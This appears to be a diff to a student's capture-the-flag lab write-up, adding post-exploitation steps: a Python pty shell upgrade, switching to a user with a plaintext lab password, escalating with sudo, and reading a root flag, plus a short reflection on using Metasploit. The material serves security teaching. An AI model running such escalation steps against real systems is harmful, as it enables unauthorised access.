@@ -143,13 +143,25 @@ cat /etc/os-release
 ```
 <img width="677" alt="Deliverable 2g" src="https://user-images.githubusercontent.com/60114072/204157401-1546a59a-0e62-4fbf-a0ed-fe9a3012d1f3.png">
 
-
 ```
 python3 -c 'import pty; pty.spawn("/bin/bash")'
-su firefart
+su gandalf (password = gandalfthewhite
 id
-cd /root
+uid
+```
+<img width="545" alt="Deliverable 2h" src="https://user-images.githubusercontent.com/60114072/204158238-50d0952c-077f-4888-8f82-ca0d26876a8e.png">
+```
+sudo -i
+whoami
+id
+pwd
+```
+<img width="367" alt="Deliverable 2i" src="https://user-images.githubusercontent.com/60114072/204158384-5a2d0288-d277-4829-976f-12971f1163f1.png">
+```
 ls
 cat root-flag.txt
-ls /home
 ```
+<img width="359" alt="Deliverable 2j" src="https://user-images.githubusercontent.com/60114072/204158397-190a3454-6b72-4b0c-aeca-0cdeb804d603.png">
+
+### Reflection
+* This lab was different, it was interesting using metasploit via the command line, I had difficulty getting the exploit to run, but all I needed to do was to change the targetURI.
